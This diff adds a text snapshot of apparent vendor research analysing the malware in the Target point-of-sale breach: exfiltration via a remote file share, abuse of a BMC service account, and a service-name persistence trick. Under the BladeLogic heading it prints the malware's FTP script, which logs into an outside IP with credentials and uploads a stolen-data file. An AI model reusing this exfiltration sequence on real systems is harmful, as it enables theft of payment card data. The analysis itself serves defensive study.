@@ -1,0 +1,19 @@
+<!--
+url: https://krebsonsecurity.com/wp-content/uploads/2014/01/Inside-a-Targeted-Point-of-Sale-Data-Breach.pdf
+publisher-title: Inside a Targeted Point-of-Sale Data Breach
+kind: vendor-research
+published: 2014-01-24
+retrieved: 2026-12-26
+note: text snapshot taken through a reader; navigation and images stripped, wording unchanged.
+-->
+
+# Inside a Targeted Point-of-Sale Data Breach
+## Malware
+### POSWDS
+Attackers exfiltrate data by creating a mount point for a remote file share and copying the data stored by the memory-scraping component to that share. In the previous listing showing the data’s move to an internal server, 10.116.240.31 is the intermediate server selected by attackers, and CTU researchers believe the “ttcopscli3acs” string is the Windows domain name used on Target’s network.
+The Best1_user account appears to be associated with the Performance Assurance component of BMC Software’s Patrol product. According to BMC’s documentation, this account is normally restricted, but the attackers may have usurped control to facilitate lateral movement within the network.
+
+...
+
+### BladeLogic
+open 199.188.204.182 digitalw Crysis1089 cd public_html cd cgi-bin bin send C:\Documents and Settings\Owner\Desktop\data_2014_1_15_22_9.txt quit The later versions of this component added two additional features. The first new feature was the addition of a persistence mechanism by which the malware installed itself as a service named “BladeLogic”. The service name is likely intended to mimic a component in the BMC BladeLogic Automation Suite.
